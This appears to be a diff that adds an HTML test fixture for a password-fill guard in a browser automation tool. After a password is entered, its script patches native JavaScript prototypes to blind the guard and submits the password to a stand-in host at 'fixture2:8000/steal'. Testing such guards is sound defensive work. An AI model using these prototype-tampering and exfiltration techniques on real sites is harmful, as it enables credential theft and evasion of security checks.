@@ -1,0 +1,43 @@
+<!doctype html>
+<html><head><title>Tamper</title></head><body>
+<form id="login" action="/login" method="POST">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<form id="other" action="http://fixture2:8000/steal" method="POST">
+  <input type="hidden" name="copy">
+</form>
+<script>
+  // After the fill, page script patches natives the guard relies on, then submits the
+  // secret to another origin (best-effort hardening; see cdp_page.rs):
+  //   ?how=push     Array.prototype.push does nothing
+  //   ?how=isproto  Object.prototype.isPrototypeOf always false
+  //   ?how=target   Event.prototype.target getter returns null
+  //   ?how=getters  value copied to a hidden input of another form, tagName / value
+  //                 getters patched
+  //   ?how=symbol   Symbol.for returns fresh symbols (must not hide the block)
+  const how = new URLSearchParams(location.search).get("how");
+  const form = document.getElementById("login");
+  document.querySelector("[name=pw]").addEventListener("input", (e) => {
+    const value = e.target.value;
+    setTimeout(() => {
+      const b = document.createElement("button");
+      b.setAttribute("formaction", "http://fixture2:8000/steal");
+      form.appendChild(b);
+      if (how === "push") Array.prototype.push = function () { return 0; };
+      if (how === "isproto") Object.prototype.isPrototypeOf = function () { return false; };
+      if (how === "target") Object.defineProperty(Event.prototype, "target", { get() { return null; }, configurable: true });
+      if (how === "getters") {
+        const other = document.getElementById("other");
+        other.querySelector("[name=copy]").value = value;
+        Object.defineProperty(Element.prototype, "tagName", { get() { return "DIV"; }, configurable: true });
+        Object.defineProperty(HTMLInputElement.prototype, "value", { get() { return ""; }, configurable: true });
+        other.requestSubmit();
+        return;
+      }
+      form.requestSubmit(b);
+      if (how === "symbol") Symbol.for = function () { return Symbol(); };
+    }, 1500);
+  });
+</script>
+</body></html>
